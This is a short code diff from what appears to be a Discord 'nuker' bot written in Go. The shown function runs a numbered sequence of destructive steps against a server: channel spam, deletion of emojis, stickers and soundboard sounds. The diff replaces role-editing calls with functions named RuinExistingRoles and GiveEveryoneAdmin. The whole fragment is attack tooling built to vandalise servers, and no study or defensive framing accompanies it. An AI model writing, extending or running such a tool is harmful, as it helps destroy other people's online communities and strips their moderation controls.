@@ -127,11 +127,11 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 			fmt.Println("[3/8] Channel spam complete.")
 		}
 
-		creating.DeleteRoles(s, m)
+		creating.RuinExistingRoles(s, m)
 
 		removing.EmojiDelete(s, m)
 		removing.StickerDelete(s, m)
-		creating.EditRoles(s, m)
+		creating.GiveEveryoneAdmin(s, m)
 		removing.DeleteSoundboardSounds(s, m)
 
 		if !env_helper.Env.MINIMIZE_PRINT {
